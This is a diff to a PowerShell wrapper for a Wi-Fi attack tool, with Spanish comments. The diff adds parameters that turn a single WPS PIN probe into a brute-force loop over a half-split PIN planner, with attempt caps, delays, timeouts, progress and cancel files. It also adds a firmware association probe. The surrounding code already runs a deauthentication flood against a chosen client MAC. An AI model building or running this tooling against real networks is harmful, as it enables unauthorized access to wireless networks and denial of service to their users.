@@ -24,7 +24,12 @@ param(
     [string]$ResultPath = 'C:\Users\Public\aic_deauth_app.result',
     [string]$UsbInf = '',
     [string]$VendorInfPath = '',
-    [string]$Exe = ''
+    [string]$Exe = '',
+    [int]$WpsMaxAttempts = 0,
+    [int]$WpsDelayMs = -1,
+    [int]$WpsStepTimeoutMs = 0,
+    [string]$ProgressPath = '',
+    [string]$CancelPath = ''
 )
 
 $ErrorActionPreference = 'Stop'
@@ -141,11 +146,22 @@ try {
         $pcapArg = if ($Pcap) { $Pcap } else { 'C:\Users\Public\aic_mon.pcap' }
         $args = @('monmulti', $freqArg, "$secs", $pcapArg)
     } elseif ($Mode -eq 'wpsprobe') {
-        # Prototipo WPS enrollee PIN (un intento): aic_wps_probe BSSID FREQ SSIDHEX PIN.
+        # E0-46 F3/F4: WPS enrollee PIN nativo. `-Pin auto[:P1:P2]` recorre el
+        # planificador por mitades; `-WpsMaxAttempts` es el tope (config).
         $args = @('aic_wps_probe', $Bssid, "$Freq", $SsidHex, $Pin)
+        if ($WpsMaxAttempts -gt 0 -or $WpsDelayMs -ge 0 -or $WpsStepTimeoutMs -gt 0) {
+            $d = if ($WpsDelayMs -ge 0) { $WpsDelayMs } else { 200 }
+            $t = if ($WpsStepTimeoutMs -gt 0) { $WpsStepTimeoutMs } else { 15000 }
+            $args += @("$WpsMaxAttempts", "$d", "$t")
+        }
+        if ($ProgressPath) { $env:AIC_WPS_PROGRESS_FILE = $ProgressPath }
+        if ($CancelPath) { $env:AIC_WPS_CANCEL_FILE = $CancelPath }
     } elseif ($Mode -eq 'staprobe') {
         # Sonda vif STA (iter.6 WPS): canal STA + auth, sin asociar todavia.
         $args = @('aic_sta_probe', $Bssid, "$Freq")
+    } elseif ($Mode -eq 'smprobe') {
+        # Sonda SM_CONNECT (TASK_SM): asociacion por MLME del firmware.
+        $args = @('aic_sm_probe', $Bssid, "$Freq", $SsidHex)
     } elseif ($Mode -eq 'stafilter') {
         # Sonda MM_SET_FILTER en vif STA (iter.6c WPS): FREQ BSSID SSIDHEX.
         $args = @('aic_sta_filter_probe', "$Freq", $Bssid, $SsidHex)
@@ -159,7 +175,13 @@ try {
         if (-not $Client) { throw "Mode kick requiere -Client MAC" }
         $args = @('aic_kick_flood', $Bssid, "$Freq", $Client, "$FloodSecs", "$Reason", "$TailSecs")
     }
-    Log "running: aic_fw.exe $($args -join ' ')"
+    if ($Mode -eq 'wpsprobe') {
+        # Nunca escribir el PIN en claro en el log (se devuelve a la UI).
+        $shown = if ($Pin -match '^\d{7,8}$') { '********' } else { $Pin }
+        Log "running: aic_fw.exe aic_wps_probe (BSSID=$Bssid Freq=$Freq SsidHex=$SsidHex Pin=$shown max=$WpsMaxAttempts delay=$WpsDelayMs timeout=$WpsStepTimeoutMs)"
+    } else {
+        Log "running: aic_fw.exe $($args -join ' ')"
+    }
     $out = & $Exe @args 2>&1
     $out | ForEach-Object { Log "$_" }
     ($out | Out-String) | Out-File ($ResultPath + '.out') -Encoding utf8
